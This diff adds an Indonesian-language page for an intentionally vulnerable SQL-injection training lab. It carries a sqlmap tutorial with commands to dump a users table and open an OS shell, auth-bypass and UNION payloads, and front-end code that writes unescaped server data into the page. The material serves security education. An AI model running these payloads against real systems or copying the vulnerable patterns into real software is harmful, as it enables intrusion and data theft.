@@ -1,0 +1,473 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>Lab Belajar SQLMap</title>
+<style>
+  :root {
+    --bg: #0f1419;
+    --panel: #171d26;
+    --panel2: #1f2733;
+    --border: #2a3444;
+    --text: #e7ecf3;
+    --muted: #8b97a8;
+    --accent: #4fd1c5;
+    --accent2: #f6ad55;
+    --danger: #fc8181;
+    --mono: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+  }
+  * { box-sizing: border-box; }
+  body {
+    margin: 0;
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+    background: var(--bg);
+    color: var(--text);
+  }
+  header {
+    background: var(--panel);
+    border-bottom: 1px solid var(--border);
+    padding: 18px 24px;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    flex-wrap: wrap;
+    gap: 12px;
+  }
+  header h1 {
+    font-size: 18px;
+    margin: 0;
+    display: flex;
+    align-items: center;
+    gap: 8px;
+  }
+  header h1 span.tag {
+    font-size: 11px;
+    background: var(--danger);
+    color: #1a0000;
+    padding: 2px 8px;
+    border-radius: 999px;
+    font-weight: 700;
+    letter-spacing: 0.5px;
+  }
+  nav {
+    display: flex;
+    gap: 6px;
+    flex-wrap: wrap;
+  }
+  nav button {
+    background: transparent;
+    border: 1px solid var(--border);
+    color: var(--muted);
+    padding: 8px 14px;
+    border-radius: 8px;
+    cursor: pointer;
+    font-size: 14px;
+    transition: 0.15s;
+  }
+  nav button:hover { color: var(--text); border-color: var(--accent); }
+  nav button.active {
+    background: var(--accent);
+    color: #04201d;
+    border-color: var(--accent);
+    font-weight: 600;
+  }
+  main {
+    max-width: 920px;
+    margin: 0 auto;
+    padding: 28px 20px 80px;
+  }
+  .page { display: none; animation: fade 0.2s ease; }
+  .page.active { display: block; }
+  @keyframes fade { from { opacity: 0; transform: translateY(4px);} to { opacity:1; transform:none;} }
+  h2 { margin-top: 0; font-size: 22px; }
+  p { line-height: 1.6; color: #c8d1dd; }
+  .card {
+    background: var(--panel);
+    border: 1px solid var(--border);
+    border-radius: 12px;
+    padding: 20px;
+    margin-bottom: 16px;
+  }
+  .grid {
+    display: grid;
+    grid-template-columns: repeat(auto-fit, minmax(240px,1fr));
+    gap: 14px;
+    margin-top: 16px;
+  }
+  .grid .card h3 { margin-top: 0; font-size: 15px; color: var(--accent); }
+  code, pre {
+    font-family: var(--mono);
+    background: #0b0f14;
+    color: #9ad3c5;
+    border-radius: 8px;
+  }
+  code { padding: 2px 6px; font-size: 13px; }
+  pre {
+    padding: 14px 16px;
+    overflow-x: auto;
+    border: 1px solid var(--border);
+    font-size: 13px;
+    line-height: 1.6;
+    white-space: pre-wrap;
+    word-break: break-word;
+  }
+  .step {
+    display: flex;
+    gap: 14px;
+    margin: 18px 0;
+  }
+  .step .num {
+    flex: none;
+    width: 30px; height: 30px;
+    border-radius: 50%;
+    background: var(--accent2);
+    color: #241300;
+    font-weight: 700;
+    display: flex; align-items: center; justify-content: center;
+    font-size: 14px;
+  }
+  .step .body h4 { margin: 2px 0 6px; font-size: 15px; }
+  label { display: block; font-size: 13px; color: var(--muted); margin: 10px 0 4px; }
+  input[type=text], input[type=password] {
+    width: 100%;
+    padding: 10px 12px;
+    border-radius: 8px;
+    border: 1px solid var(--border);
+    background: #0b0f14;
+    color: var(--text);
+    font-size: 14px;
+  }
+  button.action {
+    margin-top: 14px;
+    background: var(--accent);
+    color: #04201d;
+    border: none;
+    padding: 10px 18px;
+    border-radius: 8px;
+    font-weight: 600;
+    cursor: pointer;
+    font-size: 14px;
+  }
+  button.action:hover { filter: brightness(1.08); }
+  .result {
+    margin-top: 16px;
+    padding: 14px;
+    border-radius: 8px;
+    border: 1px solid var(--border);
+    background: #0b0f14;
+    font-size: 13px;
+    display: none;
+  }
+  .result.show { display: block; }
+  .badge-ok { color: #68d391; }
+  .badge-fail { color: var(--danger); }
+  table { width: 100%; border-collapse: collapse; margin-top: 10px; font-size: 13px; }
+  th, td { text-align: left; padding: 8px 10px; border-bottom: 1px solid var(--border); }
+  th { color: var(--muted); font-weight: 500; }
+  .warn {
+    background: rgba(252,129,129,0.1);
+    border: 1px solid rgba(252,129,129,0.4);
+    color: #ffb3b3;
+    padding: 14px 16px;
+    border-radius: 10px;
+    font-size: 14px;
+    margin-bottom: 18px;
+  }
+  .chip {
+    display: inline-block;
+    font-size: 11px;
+    background: var(--panel2);
+    color: var(--muted);
+    border: 1px solid var(--border);
+    padding: 2px 8px;
+    border-radius: 999px;
+    margin-left: 6px;
+  }
+  footer {
+    text-align: center;
+    color: var(--muted);
+    font-size: 12px;
+    padding: 20px;
+  }
+</style>
+</head>
+<body>
+
+<header>
+  <h1>🛡️ Lab Belajar SQLMap <span class="tag">khusus edukasi</span></h1>
+  <nav>
+    <button data-page="home" class="active">Home</button>
+    <button data-page="tutorial">Tutorial SQLMap</button>
+    <button data-page="login">Demo Login</button>
+    <button data-page="search">Demo Pencarian</button>
+    <button data-page="about">Disclaimer</button>
+  </nav>
+</header>
+
+<main>
+
+  <!-- HOME -->
+  <section class="page active" id="page-home">
+    <h2>Selamat datang di Lab SQL Injection</h2>
+    <p>
+      Website ini adalah <strong>target latihan</strong> yang sengaja dibuat rentan
+      terhadap SQL Injection, supaya kamu bisa belajar cara kerja
+      <code>sqlmap</code> dengan aman — tanpa menyentuh sistem orang lain.
+    </p>
+    <div class="grid">
+      <div class="card">
+        <h3>📖 Tutorial</h3>
+        <p style="margin:0;color:var(--muted);font-size:13px;">
+          Panduan langkah demi langkah install &amp; pakai sqlmap, lengkap dengan
+          perintah siap pakai untuk kedua target di bawah.
+        </p>
+      </div>
+      <div class="card">
+        <h3>🔑 Demo Login</h3>
+        <p style="margin:0;color:var(--muted);font-size:13px;">
+          Form login dengan query <em>string concatenation</em> — rentan
+          <strong>auth bypass</strong> &amp; <strong>UNION-based</strong> injection.
+        </p>
+      </div>
+      <div class="card">
+        <h3>🔍 Demo Pencarian</h3>
+        <p style="margin:0;color:var(--muted);font-size:13px;">
+          Endpoint pencarian produk via parameter GET — cocok untuk latihan
+          sqlmap mode <code>-u</code> langsung dari URL.
+        </p>
+      </div>
+    </div>
+    <div class="card" style="margin-top:20px;">
+      <h3 style="margin-top:0;">Kenapa bisa "diretas"?</h3>
+      <p style="margin-bottom:0;">
+        Kedua endpoint (<code>/api/login</code> dan <code>/api/search</code>)
+        membangun query SQL dengan cara menempel langsung input user ke dalam
+        teks query (string concatenation), bukan memakai
+        <em>parameterized query</em>. Inilah penyebab utama kerentanan SQL
+        Injection di dunia nyata — dan ini yang akan kamu eksploitasi di sini
+        untuk belajar.
+      </p>
+    </div>
+  </section>
+
+  <!-- TUTORIAL -->
+  <section class="page" id="page-tutorial">
+    <h2>Tutorial: Belajar SQLMap dari Nol</h2>
+    <p>
+      sqlmap adalah tool open-source untuk mendeteksi dan mengeksploitasi
+      kerentanan SQL Injection secara otomatis. Install dari HP (Termux) atau
+      laptop (Kali Linux / pip), lalu arahkan ke domain Vercel kamu sendiri
+      setelah lab ini di-deploy.
+    </p>
+
+    <div class="step">
+      <div class="num">1</div>
+      <div class="body">
+        <h4>Install sqlmap</h4>
+        <pre># Termux (Android)
+pkg install python git -y
+git clone https://github.com/sqlmapproject/sqlmap.git
+cd sqlmap
+python sqlmap.py --version
+
+# Kali Linux / Debian — biasanya sudah ada
+sqlmap --version
+
+# Lewat pip (semua OS dengan Python)
+pip install sqlmap</pre>
+      </div>
+    </div>
+
+    <div class="step">
+      <div class="num">2</div>
+      <div class="body">
+        <h4>Deploy lab ini ke Vercel</h4>
+        <p style="margin-top:0;">
+          Upload isi zip ini ke repo GitHub, lalu import ke
+          <strong>vercel.com → New Project</strong>. Catat URL yang diberikan,
+          misalnya <code>https://lab-kamu.vercel.app</code>.
+        </p>
+      </div>
+    </div>
+
+    <div class="step">
+      <div class="num">3</div>
+      <div class="body">
+        <h4>Target #1 — Demo Pencarian (GET, paling mudah)</h4>
+        <p style="margin-top:0;">Deteksi otomatis semua jenis injeksi pada parameter <code>keyword</code>:</p>
+        <pre>sqlmap -u "https://lab-kamu.vercel.app/api/search?keyword=test" --batch</pre>
+        <p>Kalau rentan, lanjutkan untuk melihat isi database:</p>
+        <pre># Lihat daftar database
+sqlmap -u "https://lab-kamu.vercel.app/api/search?keyword=test" --batch --dbs
+
+# Lihat tabel
+sqlmap -u "https://lab-kamu.vercel.app/api/search?keyword=test" --batch -D main --tables
+
+# Dump isi tabel users (harusnya ketemu akun admin!)
+sqlmap -u "https://lab-kamu.vercel.app/api/search?keyword=test" --batch -D main -T users --dump</pre>
+      </div>
+    </div>
+
+    <div class="step">
+      <div class="num">4</div>
+      <div class="body">
+        <h4>Target #2 — Demo Login (POST + JSON body)</h4>
+        <p style="margin-top:0;">
+          Untuk request POST dengan body JSON, sqlmap perlu diberi tahu format
+          datanya lewat <code>--data</code> dan header <code>Content-Type</code>:
+        </p>
+        <pre>sqlmap -u "https://lab-kamu.vercel.app/api/login" \
+  --data='{"username":"admin","password":"test"}' \
+  --headers="Content-Type: application/json" \
+  -p username --batch --dbms=sqlite</pre>
+        <p>
+          Coba juga <strong>auth bypass manual</strong> dulu lewat form Demo
+          Login di tab sebelah, dengan payload di kolom password:
+        </p>
+        <pre>' OR '1'='1</pre>
+      </div>
+    </div>
+
+    <div class="step">
+      <div class="num">5</div>
+      <div class="body">
+        <h4>Opsi lanjutan yang berguna</h4>
+        <pre>--risk=3 --level=5      # payload lebih agresif & lebih banyak varian
+--technique=BEUSTQ      # pilih teknik: Boolean, Error, Union, Stacked, Time, Query
+--current-db            # nama database aktif
+--tables -T users --columns   # lihat struktur kolom tabel
+--os-shell               # (hanya jika permission DB mendukung — jangan di sini)</pre>
+      </div>
+    </div>
+
+    <div class="warn">
+      ⚠️ Jalankan sqlmap <strong>hanya</strong> ke domain Vercel milikmu sendiri
+      dari lab ini. Jangan pernah mengarahkannya ke website orang lain tanpa izin.
+    </div>
+  </section>
+
+  <!-- DEMO LOGIN -->
+  <section class="page" id="page-login">
+    <h2>Demo Login <span class="chip">rentan auth bypass</span></h2>
+    <p>Query di balik layar: <code>SELECT ... WHERE username='...' AND password='...'</code></p>
+    <div class="card">
+      <label>Username</label>
+      <input type="text" id="login-username" placeholder="contoh: admin" />
+      <label>Password</label>
+      <input type="text" id="login-password" placeholder="coba: ' OR '1'='1" />
+      <button class="action" onclick="doLogin()">Login</button>
+      <div class="result" id="login-result"></div>
+    </div>
+    <div class="card">
+      <h3 style="margin-top:0;font-size:14px;color:var(--muted);">Contoh payload untuk dicoba manual</h3>
+      <table>
+        <tr><th>Password</th><th>Efek</th></tr>
+        <tr><td><code>' OR '1'='1</code></td><td>Login tanpa tahu password asli</td></tr>
+        <tr><td><code>' OR '1'='1' -- </code></td><td>Comment-out sisa query</td></tr>
+        <tr><td><code>' UNION SELECT 1,'hacker','admin','x'-- </code></td><td>Union-based, masuk sebagai user palsu</td></tr>
+      </table>
+    </div>
+  </section>
+
+  <!-- DEMO SEARCH -->
+  <section class="page" id="page-search">
+    <h2>Demo Pencarian Produk <span class="chip">rentan via parameter GET</span></h2>
+    <p>Query: <code>SELECT ... WHERE name LIKE '%keyword%'</code> — cocok untuk sqlmap <code>-u</code> langsung.</p>
+    <div class="card">
+      <label>Kata kunci</label>
+      <input type="text" id="search-keyword" placeholder="coba: ' OR '1'='1" />
+      <button class="action" onclick="doSearch()">Cari</button>
+      <div class="result" id="search-result"></div>
+    </div>
+  </section>
+
+  <!-- ABOUT / DISCLAIMER -->
+  <section class="page" id="page-about">
+    <h2>Disclaimer</h2>
+    <div class="card">
+      <p>
+        Lab ini dibuat <strong>semata-mata untuk edukasi</strong> tentang cara
+        kerja SQL Injection dan tool <code>sqlmap</code>. Semua data (user,
+        produk) adalah data dummy, bukan data nyata siapapun.
+      </p>
+      <p>
+        Gunakan sqlmap dan teknik di lab ini <strong>hanya</strong> terhadap
+        deployment milikmu sendiri. Menjalankan tool ini ke sistem milik orang
+        lain tanpa izin tertulis adalah tindakan ilegal di hampir semua negara.
+      </p>
+      <p style="margin-bottom:0;">
+        Tujuan akhirnya: supaya kamu paham cara mendeteksi &amp; memperbaiki
+        kerentanan ini (lewat <em>parameterized query</em> / prepared
+        statement) di kode yang kamu tulis sendiri nanti.
+      </p>
+    </div>
+  </section>
+
+</main>
+
+<footer>Lab Belajar SQLMap · untuk tujuan edukasi keamanan siber</footer>
+
+<script>
+  document.querySelectorAll('nav button').forEach(btn => {
+    btn.addEventListener('click', () => {
+      document.querySelectorAll('nav button').forEach(b => b.classList.remove('active'));
+      document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+      btn.classList.add('active');
+      document.getElementById('page-' + btn.dataset.page).classList.add('active');
+    });
+  });
+
+  async function doLogin() {
+    const username = document.getElementById('login-username').value;
+    const password = document.getElementById('login-password').value;
+    const box = document.getElementById('login-result');
+    box.className = 'result show';
+    box.textContent = 'Mengirim request...';
+    try {
+      const res = await fetch('/api/login', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ username, password })
+      });
+      const data = await res.json();
+      box.innerHTML =
+        '<div class="' + (data.success ? 'badge-ok' : 'badge-fail') + '">' +
+        (data.success ? '✅ ' : '❌ ') + (data.message || 'Terjadi kesalahan') + '</div>' +
+        (data.error ? '<div style="color:var(--danger);margin-top:6px;">Detail error: ' + data.error + '</div>' : '') +
+        (data.user ? '<pre>' + JSON.stringify(data.user, null, 2) + '</pre>' : '') +
+        '<div style="color:var(--muted);margin-top:8px;">Query yang dijalankan:</div>' +
+        '<pre>' + (data.query_debug || '-') + '</pre>';
+    } catch (e) {
+      box.textContent = 'Error: ' + e.message;
+    }
+  }
+
+  async function doSearch() {
+    const keyword = document.getElementById('search-keyword').value;
+    const box = document.getElementById('search-result');
+    box.className = 'result show';
+    box.textContent = 'Mencari...';
+    try {
+      const res = await fetch('/api/search?keyword=' + encodeURIComponent(keyword));
+      const data = await res.json();
+      let rows = '';
+      if (data.results && data.results.length) {
+        rows = '<table><tr><th>ID</th><th>Nama</th><th>Kategori</th><th>Harga</th></tr>' +
+          data.results.map(r => `<tr><td>${r.id}</td><td>${r.name}</td><td>${r.category}</td><td>Rp${r.price}</td></tr>`).join('') +
+          '</table>';
+      } else {
+        rows = '<div style="color:var(--muted);">Tidak ada hasil.</div>';
+      }
+      box.innerHTML = rows +
+        (data.error ? '<div style="color:var(--danger);margin-top:6px;">Detail error: ' + data.error + '</div>' : '') +
+        '<div style="color:var(--muted);margin-top:8px;">Query yang dijalankan:</div>' +
+        '<pre>' + (data.query_debug || '-') + '</pre>';
+    } catch (e) {
+      box.textContent = 'Error: ' + e.message;
+    }
+  }
+</script>
+
+</body>
+</html>
